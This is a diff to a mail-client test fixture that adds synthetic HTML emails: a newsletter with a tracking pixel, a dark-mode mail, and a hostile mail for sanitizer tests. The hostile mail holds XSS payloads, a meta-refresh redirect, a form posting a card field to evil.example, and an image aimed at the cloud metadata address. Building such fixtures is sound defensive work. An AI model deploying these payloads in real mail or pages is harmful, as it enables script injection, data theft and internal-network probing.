@@ -41,6 +41,8 @@ export interface Seed {
   pinned?: boolean;
   count?: number;
   oneClick?: boolean;
+  /** Card 24: the text/html part as written ({{IMAGES}} is the fake's image host); else one <p> per paragraph. */
+  html?: () => string;
   /** Joins the thread of another seed. */
   thread?: string;
   minutesAgo: number;
@@ -87,7 +89,39 @@ export const SEEDS: Seed[] = [
     subject: "Your ticket: Berlin to Prague, Dec 12, 08:46", body: ["Coach 7, seat 64. Show the QR code on your phone."] },
   { id: "u5", kind: "notif", account: "work", from: "Repo Bot", email: "no-reply@repo.example", minutesAgo: 4100,
     subject: "Pull request #17 was merged", body: ["Merged into main."] },
+  { id: "h1", kind: "news", account: "home", unread: true, from: "Northwind Outfitters", email: "deals@northwind.example", minutesAgo: 240,
+    subject: "Code WARM: 30% off winter layers", body: ["Winter layers, 30% off with code WARM.", "Shop now: https://northwind.example/sale"], html: () => NEWSLETTER_HTML },
+  { id: "h2", kind: "news", account: "home", from: "Prize Desk", email: "win@prizedesk.example", minutesAgo: 260,
+    subject: "You have won (hostile HTML test mail)", body: ["Claim your prize."], html: () => HOSTILE_HTML },
+  { id: "h3", kind: "news", account: "home", from: "Nightjar Notes", email: "notes@nightjar.example", minutesAgo: 270,
+    subject: "Night mode issue: stars over the bay", body: ["This mail has its own dark look."], html: () => DARK_HTML },
 ];
+
+/** Card 24 F: a dark aware mail, with a color-scheme meta and its own dark rule. Synthetic. */
+export const DARK_HTML = `<html><head><meta name="color-scheme" content="light dark"><meta name="supported-color-schemes" content="light dark">
+<style>body{background:#ffffff;color:#111111}@media (prefers-color-scheme: dark){body{background:#000000;color:#f5f5f5}a{color:#8ab4f8}}</style></head>
+<body><h1>Stars over the bay</h1><p>This mail has its own dark look.</p><a href="https://nightjar.example/issue">Read online</a></body></html>`;
+
+/** Card 24: a 600 px table newsletter with 3 remote images, a 1x1 tracker, a style element and a link. Synthetic. */
+export const NEWSLETTER_HTML = `<!doctype html><html><head><meta charset="utf-8"><title>Northwind</title>
+<style>.wrap{width:600px;margin:0 auto;font-family:Arial,sans-serif}.hero{background:url("{{IMAGES}}/images/hero.png") #1d3557;color:#fff}a.cta{background:#e63946;color:#fff;padding:12px 24px}</style></head>
+<body style="margin:0;background:#f1faee"><table class="wrap" width="600" cellpadding="0" cellspacing="0" border="0" align="center">
+<tr><td class="hero" style="padding:24px"><img src="{{IMAGES}}/images/logo.png" width="120" height="40" alt="Northwind"></td></tr>
+<tr><td><img src="{{IMAGES}}/images/banner.png" width="600" height="240" alt="Winter layers, 30% off"></td></tr>
+<tr><td style="padding:24px;font-size:18px">Winter layers, 30% off with code <b>WARM</b>.</td></tr>
+<tr><td style="padding:0 24px 24px"><a class="cta" href="https://northwind.example/sale">Shop now</a></td></tr>
+<tr><td><img src="{{IMAGES}}/images/footer.png" width="600" height="80" alt=""></td></tr>
+</table><img src="{{IMAGES}}/images/open.gif?r=home" width="1" height="1" alt=""></body></html>`;
+
+/** Card 24: everything the sanitizer must remove or neuter. Synthetic. */
+export const HOSTILE_HTML = `<html><head><meta http-equiv="refresh" content="0;url=https://evil.example/"><base href="https://evil.example/">
+<link rel="stylesheet" href="https://evil.example/x.css"><style>@import url("https://evil.example/i.css");.x{background:url(javascript:alert(1))}.y{width:expression(alert(1))}.z{position:fixed;top:0}</style></head>
+<body><script>alert(1)</script><p onclick="alert(1)">Claim your prize.</p>
+<img src="x" onerror="alert(1)"><a href="javascript:alert(1)">claim</a><a href="&#106;avascript&colon;alert(1)">claim 2</a>
+<iframe src="https://evil.example/frame"></iframe><form action="https://evil.example/steal"><input name="card"><button formaction="https://evil.example/b">Send</button><span>form text</span></form>
+<svg><script>alert(1)</script><circle r="4"/></svg><div style="background:url(javascript:alert(1))">styled</div>
+<img src="http://169.254.169.254/latest/meta-data/" alt="metadata"><img src="http://10.0.0.7/admin.png" alt="private"><img src="cid:logo@prize" alt="inline" width="40" height="20">
+<object data="https://evil.example/o"></object><embed src="https://evil.example/e"><noscript><p>no script text</p></noscript></body></html>`;
 
 /** Held back from the mailbox; the incremental sync test adds it. */
 export const HELD_BACK: Seed = {
@@ -104,7 +138,7 @@ function textPart(partId: string, mimeType: string, text: string): GmailPart {
 }
 
 /** Builds the Gmail messages for one seed: `count` messages, the last one from the sender. */
-export function seedToMessages(seed: Seed, historyId: number): GmailMessage[] {
+export function seedToMessages(seed: Seed, historyId: number, images = "http://127.0.0.1"): GmailMessage[] {
   const me = FIXTURE_ACCOUNTS.find((a) => a.id === seed.account)!;
   const sender = `${seed.from} <${seed.email}>`;
   const count = seed.count ?? 1;
@@ -114,7 +148,7 @@ export function seedToMessages(seed: Seed, historyId: number): GmailMessage[] {
     const fromSender = (count - 1 - i) % 2 === 0;
     const paragraphs = last ? seed.body : [`Earlier note ${i + 1} in this thread.`];
     const text = paragraphs.join("\n\n");
-    const html = paragraphs.map((p) => `<p>${esc(p)}</p>`).join("");
+    const html = last && seed.html ? seed.html().replaceAll("{{IMAGES}}", images) : paragraphs.map((p) => `<p>${esc(p)}</p>`).join("");
     const at = NOW - (seed.minutesAgo + (count - 1 - i) * 90) * 60_000;
     const headers: GmailHeader[] = [
       { name: "From", value: fromSender ? sender : `${me.name} <${me.email}>` },
